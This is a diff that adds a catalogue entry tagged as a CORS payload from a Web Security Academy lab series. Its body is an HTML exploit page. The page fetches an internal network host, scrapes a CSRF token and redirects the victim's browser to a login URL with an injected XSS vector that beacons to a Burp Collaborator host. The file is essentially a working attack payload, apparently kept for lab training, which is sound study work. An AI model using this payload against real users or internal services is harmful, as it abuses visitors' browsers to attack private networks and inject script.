@@ -1,0 +1,42 @@
+id: wsa/cors/lab-04/cors-lab-04-step-2.html
+title: cors-lab-04-step-2.html
+category: Payloads
+tool: null
+vuln_class: Cors
+tags:
+- wsa
+- cors
+- html
+source_repo: Web-Security-Academy-Series
+source_path: cors/lab-04/cors-lab-04-step-2.html
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/cors/lab-04/cors-lab-04-step-2.html
+source_license: GPL-3.0-or-later
+upstream_hash: ddd233cf0d774236bf6590af50db6645440394cbdb28f4a77eece183dd1c041a
+ingest_hash: faa6bd515b36d8f55bd72781e43c7542317dd5f3000bb773622a631a13a96124
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: |-
+  # cors-lab-04-step-2.html
+
+  ```html
+  <html>
+      <script>
+          collaboratorURL = 'http://d4i329wl1e1wjgh7cec94oo51w7mvb.burpcollaborator.net'
+          url = 'http://192.168.0.181:8080'
+
+          fetch(url)
+          .then(response => response.text())
+          .then(text =>{
+              try {
+                  xss_vector = '"><img src='+collaboratorURL+'?foundXSS=1>';
+                  login_path = '/login?username='+encodeURIComponent(xss_vector)+'&password=random&csrf='+text.match(/csrf" value="([^"]+)"/);
+                  location = url + login_path;
+
+              } catch(err){
+
+              }
+          });
+      </script>
+  </html>
+  ```
